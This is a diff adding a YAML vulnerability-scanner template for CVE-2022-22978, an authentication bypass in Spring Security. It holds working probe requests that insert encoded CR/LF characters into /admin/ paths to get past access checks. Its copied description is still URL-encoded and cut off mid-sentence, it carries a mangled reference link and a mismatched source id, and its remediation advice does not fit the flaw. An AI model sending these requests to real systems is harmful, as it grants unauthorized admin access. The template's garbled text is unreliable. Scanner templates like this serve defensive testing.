@@ -1,0 +1,134 @@
+Id:
+VulnIde: 'vuln-Tss-6155'
+Name: 'VMware Spring Security 身份认证绕过漏洞 CVE-2022-22978'
+CVEId: 'CVE-2022-22978'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/admin/%0dtest'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/admin/%0a%0d%0dtest'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】VMware Spring Security 身份认证绕过漏洞 CVE-2022-22978
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EVMware Spring Security 身份认证绕过漏洞 CVE-2022-22978%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EVMware Spring Security是美国威睿（VMware）公司的一套为基于Spring的应用程序提供说明性安全保护的安全框架。VMware Spring Security存在授权问题漏洞，该漏洞源于在应用程序中使用 RegexRequestMatcher 以及正则表达式的通配符（%3Cstrong%3E.%3C/strong%3E）处理不受信任的输入时存在输入验证错误。%3C/p%3E
+  %3Cp%3E参考链接：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://xz.aliyun.com/t/11473"%3Ehttps://xz.aliyun.com/t/11473%3C/a%3E%3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3ESpring Security 5.5.x < 5.5.7 
+  Spring Security 5.6.x < 5.6.4 
+  Spring Security 其他低版本同样受影响
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E正常访问/admin/下任何路由均会提示403。%3C/p%3E
+  %3Cp%3E在/admin/下任何路由中，插入%0a或者%0d,即可绕过验证访问页面。%3C/p%3E
+  %3Cp%3Epoc：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E/admin/%0a%0d
+  %3C/pre%3E
+  %3Cp%3E例如：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /admin/%0atest HTTP/1.1
+  %3C/pre%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /admin/%0dtest HTTP/1.1
+  %3C/pre%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /admin/%0a%0d%0dtest HTTP/1.1
+  %3C/pre%3E
+  # VMware Spring Security 身份认证绕过漏洞 CVE-2022-22978
+  ## 漏洞描述
+  VMware Spring Security是美国威睿（VMware）公司的一套为基于Spring的应用程序提供说明性安全保护的安全框架。VMware
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-11802）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111802
+  https://xz.aliyun.com/t/11473
+  https://xz.aliyun.com/t/11473%3C/a%3E%3C/li%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: VMware Spring Security 身份认证绕过漏洞 CVE-2022-22978
+    Description: |
+      【语料描述】VMware Spring Security 身份认证绕过漏洞 CVE-2022-22978
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EVMware Spring Security 身份认证绕过漏洞 CVE-2022-22978%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EVMware Spring Security是美国威睿（VMware）公司的一套为基于Spring的应用程序提供说明性安全保护的安全框架。VMware Spring Security存在授权问题漏洞，该漏洞源于在应用程序中使用 RegexRequestMatcher 以及正则表达式的通配符（%3Cstrong%3E.%3C/strong%3E）处理不受信任的输入时存在输入验证错误。%3C/p%3E
+      %3Cp%3E参考链接：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://xz.aliyun.com/t/11473"%3Ehttps://xz.aliyun.com/t/11473%3C/a%3E%3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3ESpring Security 5.5.x < 5.5.7 
+      Spring Security 5.6.x < 5.6.4 
+      Spring Security 其他低版本同样受影响
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E正常访问/admin/下任何路由均会提示403。%3C/p%3E
+      %3Cp%3E在/admin/下任何路由中，插入%0a或者%0d,即可绕过验证访问页面。%3C/p%3E
+      %3Cp%3Epoc：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E/admin/%0a%0d
+      %3C/pre%3E
+      %3Cp%3E例如：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /admin/%0atest HTTP/1.1
+      %3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /admin/%0dtest HTTP/1.1
+      %3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /admin/%0a%0d%0dtest HTTP/1.1
+      %3C/pre%3E
+      # VMware Spring Security 身份认证绕过漏洞 CVE-2022-22978
+      ## 漏洞描述
+      VMware Spring Security是美国威睿（VMware）公司的一套为基于Spring的应用程序提供说明性安全保护的安全框架。VMware
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-11802）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-11802)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-11802). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
